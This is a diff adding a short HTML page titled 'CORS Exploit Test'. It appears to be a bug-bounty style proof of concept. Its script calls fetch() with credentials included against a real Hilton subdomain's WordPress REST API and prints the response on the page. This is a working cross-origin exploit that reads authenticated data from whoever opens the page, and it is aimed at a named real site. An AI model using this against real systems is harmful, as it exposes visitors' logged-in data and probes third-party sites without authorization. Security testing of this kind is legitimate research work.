@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h2>CORS Exploit Test</h2>
+
+<button onclick="cors()">Run Test</button>
+
+<pre id="out"></pre>
+
+<script>
+function cors() {
+    fetch("https://travelwithpurpose.hilton.com/wp-json/", {
+        method: "GET",
+        credentials: "include"
+    })
+    .then(r => r.text())
+    .then(t => document.getElementById("out").textContent = t)
+    .catch(e => document.getElementById("out").textContent = "Error: " + e);
+}
+</script>
+
+</body>
+</html>
